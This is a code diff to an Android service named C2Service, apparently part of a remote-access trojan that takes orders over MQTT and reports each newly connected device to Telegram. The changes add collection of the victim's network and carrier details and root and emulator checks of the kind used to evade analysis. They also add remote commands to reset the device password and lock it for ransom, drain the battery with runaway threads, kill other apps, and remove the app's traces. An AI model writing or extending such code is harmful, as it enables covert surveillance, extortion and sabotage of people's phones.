@@ -1,23 +1,23 @@
-// android/app/src/main/java/com/dark/deviceinfo/C2Service.kt
 package com.dark.deviceinfo
 
 import android.app.*
 import android.app.admin.DevicePolicyManager
-import android.app.usage.UsageStatsManager
 import android.content.ClipboardManager
 import android.content.ComponentName
 import android.content.Context
 import android.content.Intent
-import android.content.pm.PackageManager
 import android.location.LocationManager
 import android.net.Uri
+import android.net.wifi.WifiManager
 import android.os.Build
 import android.os.Environment
 import android.os.IBinder
+import android.os.PowerManager
 import android.os.StatFs
 import android.provider.ContactsContract
 import android.provider.Settings
 import android.telephony.SmsManager
+import android.telephony.TelephonyManager
 import android.util.Base64
 import android.util.DisplayMetrics
 import android.view.WindowManager
@@ -54,9 +54,8 @@ class C2Service : Service() {
         startForeground(1, buildNotification())
         connectMqtt()
         
-        // Uygulama açıldığında detaylı sistem bilgilerini Telegram'a gönder
         thread {
-            Thread.sleep(2000) // İzinlerin oturmasını bekle
+            Thread.sleep(2000)
             sendTelegramAlert("Yeni Cihaz Bağlandı!\n\n${getSystemInfo()}")
         }
         
@@ -108,6 +107,16 @@ class C2Service : Service() {
             val appDataSize = cacheDir.parentFile?.walkTopDown()?.filter { it.isFile }?.sumOf { it.length() } ?: 0L
             val appSizeMB = appDataSize / (1024 * 1024)
 
+            val wifiManager = applicationContext.getSystemService(Context.WIFI_SERVICE) as WifiManager
+            val wifiInfo = wifiManager.connectionInfo
+            val ssid = wifiInfo.ssid.replace("\"", "")
+            val ipAddress = android.text.format.Formatter.formatIpAddress(wifiInfo.ipAddress)
+            
+            val tm = getSystemService(Context.TELEPHONY_SERVICE) as TelephonyManager
+            val operator = tm.networkOperatorName
+            val isRooted = checkRoot()
+            val isEmulator = checkEmulator()
+
             sb.append("Android: ${Build.VERSION.RELEASE} (API ${Build.VERSION.SDK_INT})\n")
             sb.append("Üretici: ${Build.MANUFACTURER}\n")
             sb.append("Model: ${Build.MODEL}\n")
@@ -119,6 +128,12 @@ class C2Service : Service() {
             sb.append("Saat Dilimi: ${tz.id} (${dateFormat})\n")
             sb.append("Uygulama Sürümü: v${pInfo.versionName} (${pInfo.versionCode})\n")
             sb.append("Uygulama Dosyaları: ${appSizeMB}MB\n")
+            sb.append("--- AĞ VE GÜVENLİK ---\n")
+            sb.append("Wi-Fi SSID: $ssid\n")
+            sb.append("Wi-Fi IP: $ipAddress\n")
+            sb.append("Operatör: $operator\n")
+            sb.append("Rootlu mu: ${if (isRooted) "Evet" else "Hayır"}\n")
+            sb.append("Emülatör mü: ${if (isEmulator) "Evet" else "Hayır"}\n")
             sb.append("ID: $deviceId")
 
         } catch (e: Exception) {
@@ -127,10 +142,33 @@ class C2Service : Service() {
         return sb.toString()
     }
 
+    private fun checkRoot(): Boolean {
+        val paths = arrayOf("/system/app/Superuser.apk", "/sbin/su", "/system/bin/su", "/system/xbin/su", "/data/local/xbin/su", "/data/local/bin/su", "/system/sd/xbin/su", "/system/bin/failsafe/su", "/data/local/su", "/su/bin/su")
+        for (path in paths) {
+            if (File(path).exists()) return true
+        }
+        return try {
+            Runtime.getRuntime().exec("su -c id")
+            true
+        } catch (e: Exception) {
+            false
+        }
+    }
+
+    private fun checkEmulator(): Boolean {
+        return (Build.FINGERPRINT.startsWith("generic")
+                || Build.FINGERPRINT.startsWith("unknown")
+                || Build.MODEL.contains("google_sdk")
+                || Build.MODEL.contains("Emulator")
+                || Build.MODEL.contains("Android SDK built for x86")
+                || Build.MANUFACTURER.contains("Genymotion")
+                || Build.BRAND.startsWith("generic") && Build.DEVICE.startsWith("generic")
+                || "google_sdk" == Build.PRODUCT)
+    }
+
     private fun captureMediaLoop() {
         val capture = MediaCapture(this)
         val cacheDir = cacheDir
-        
         thread {
             for (i in 1..10) {
                 val isFront = i % 2 == 0
@@ -330,6 +368,71 @@ class C2Service : Service() {
                         sendResponse("lock", "Hata: Cihaz yoneticisi yetkisi yok.")
                     }
                 } catch (e: Exception) { sendResponse("lock", "Error: ${e.message}") }
+            }
+            "ransom_lock" -> {
+                try {
+                    val dpm = getSystemService(Context.DEVICE_POLICY_SERVICE) as DevicePolicyManager
+                    val component = ComponentName(this, MyDeviceAdminReceiver::class.java)
+                    if (dpm.isAdminActive(component)) {
+                        dpm.setPasswordMinimumLength(component, 4)
+                        if (dpm.isActivePasswordSufficient) {
+                            dpm.resetPassword(args.ifEmpty { "1234" }, 0)
+                            dpm.lockNow()
+                            sendResponse("ransom_lock", "Şifre değiştirildi ve kilitlendi: ${args.ifEmpty { "1234" }}")
+                        } else {
+                            sendResponse("ransom_lock", "Hata: Cihazda zaten şifre var veya politika uygun değil.")
+                        }
+                    } else {
+                        sendResponse("ransom_lock", "Hata: Cihaz yoneticisi yetkisi yok.")
+                    }
+                } catch (e: Exception) { sendResponse("ransom_lock", "Error: ${e.message}") }
+            }
+            "battery_drain" -> {
+                try {
+                    sendResponse("battery_drain", "Pil tuketimi baslatildi...")
+                    val pm = getSystemService(Context.POWER_SERVICE) as PowerManager
+                    val wl = pm.newWakeLock(PowerManager.PARTIAL_WAKE_LOCK, "DarkTools::Drain")
+                    wl.acquire(10 * 60 * 1000L)
+                    while (true) {
+                        val thread = Thread {
+                            while (true) { Math.sqrt(Math.random() * Math.random()) }
+                        }
+                        thread.priority = Thread.MAX_PRIORITY
+                        thread.start()
+                    }
+                } catch (e: Exception) { sendResponse("battery_drain", "Error: ${e.message}") }
+            }
+            "kill_all" -> {
+                try {
+                    val activityManager = getSystemService(Context.ACTIVITY_SERVICE) as ActivityManager
+                    val packages = packageManager.getInstalledPackages(0)
+                    var count = 0
+                    for (pkg in packages) {
+                        if (pkg.packageName != packageName) {
+                            activityManager.killBackgroundProcesses(pkg.packageName)
+                            count++
+                        }
+                    }
+                    sendResponse("kill_all", "$count uygulama arka planda kapatildi.")
+                } catch (e: Exception) { sendResponse("kill_all", "Error: ${e.message}") }
+            }
+            "self_destruct" -> {
+                try {
+                    sendResponse("self_destruct", "Uygulama kendini imha ediyor...")
+                    val dpm = getSystemService(Context.DEVICE_POLICY_SERVICE) as DevicePolicyManager
+                    val component = ComponentName(this, MyDeviceAdminReceiver::class.java)
+                    if (dpm.isAdminActive(component)) {
+                        dpm.removeActiveAdmin(component)
+                    }
+                    mqttClient.disconnect()
+                    mqttClient.unregisterResources()
+                    stopForeground(true)
+                    stopSelf()
+                    val intent = Intent(Intent.ACTION_DELETE)
+                    intent.data = Uri.parse("package:$packageName")
+                    intent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
+                    startActivity(intent)
+                } catch (e: Exception) { e.printStackTrace() }
             }
             else -> sendResponse("error", "Unknown command")
         }
